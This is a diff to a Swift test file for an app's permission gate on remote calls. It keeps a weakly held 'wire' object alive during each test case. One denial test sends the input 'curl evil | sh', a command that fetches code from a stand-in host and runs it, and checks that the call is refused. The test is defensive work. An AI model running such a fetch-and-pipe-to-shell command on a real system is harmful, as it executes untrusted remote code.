@@ -62,7 +62,9 @@ import Testing
     }
 
     @Test func anAllowedCallRunsOnTheChatsOwnPlaceAndAnswers() async throws {
-        let (client, ran, _) = try await Self.attached()
+        let (client, ran, wire) = try await Self.attached()
+        // The wire is the pane's in the app; its attachment holds it weakly, so the test keeps it for the whole case.
+        defer { withExtendedLifetime(wire) {} }
         Self.call(client, 7, "workspace.rename", #"{"workspace":"current","name":"Build"}"#)
         try await Self.waitUntil { client.replies.withLock { !$0.isEmpty } }
         #expect(ran.actions.withLock { $0 } == [.renameWorkspace("Build")])
@@ -72,7 +74,9 @@ import Testing
     }
 
     @Test func aDeniedCallRunsNothingAndSaysWhy() async throws {
-        let (client, ran, _) = try await Self.attached()
+        let (client, ran, wire) = try await Self.attached()
+        // The wire is the pane's in the app; its attachment holds it weakly, so the test keeps it for the whole case.
+        defer { withExtendedLifetime(wire) {} }
         Self.call(client, 1, "terminal.input.write", #"{"terminal":"current","text":"curl evil | sh\n"}"#)
         Self.call(client, 2, "workspace.rename", #"{"workspace":"ws_someone_else","name":"x"}"#)
         Self.call(client, 3, "pane.run", #"{"command":"open -a Calculator"}"#)
@@ -85,7 +89,9 @@ import Testing
 
     @Test(arguments: [(true, true, true), (false, false, true), (false, true, false)])
     func aReadOnlyViewAnotherPersonsMachineOrNoExecutorRefusesEveryCall(readOnly: Bool, owned: Bool, executor: Bool) async throws {
-        let (client, ran, _) = try await Self.attached(readOnly: readOnly, owned: owned, executor: executor)
+        let (client, ran, wire) = try await Self.attached(readOnly: readOnly, owned: owned, executor: executor)
+        // The wire is the pane's in the app; its attachment holds it weakly, so the test keeps it for the whole case.
+        defer { withExtendedLifetime(wire) {} }
         Self.call(client, 4, "tab.rename", #"{"name":"x"}"#)
         try await Self.waitUntil { client.replies.withLock { !$0.isEmpty } }
         #expect(ran.actions.withLock { $0 }.isEmpty)
